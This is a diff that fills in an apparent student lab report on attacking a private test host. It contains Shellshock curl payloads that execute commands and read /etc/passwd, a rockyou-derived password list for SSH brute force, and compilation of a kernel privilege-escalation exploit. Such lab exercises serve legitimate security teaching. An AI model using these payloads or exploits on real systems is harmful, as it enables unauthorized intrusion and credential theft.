@@ -48,11 +48,31 @@ sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,c
 **The techniques you used to invoke remote code execution**
 I used the following curl commands to invoke remote code execution.
 ```
+# cat /etc/passwd
+curl -H 'User-Agent: () { :; }; echo ; /bin/echo "$(< /etc/passwd)"' http://10.0.5.23/cgi-bin/status
+
+# Code of status cgi
+curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat *' bash -s :'' http://10.0.5.23/cgi-bin/status
+
+# ifconfig
+curl -H 'User-Agent: () { :; }; echo ; echo ; /sbin/ifconfig' bash -s :'' http://10.0.5.23/cgi-bin/status
 ```
 
 **The generation of a list of passwords and subsequent ssh bruteforce**
+```
+cat rockyou.txt | grep samwise > rockYou.txt
+```
+
 **Transfer of files using python and wget or any other mechanism you chose**
+```
+sudo scp 40839.c samwise@<ip>
+```
+
 **Compiling and running a privilege escalation exploit (It can be different than the demo!)**
+```
+# Ran the 40839 C exploit specifying the two linked libraries.
+gcc 40839.c -o cow -lpthread -lcrypt
+```
 
 
 
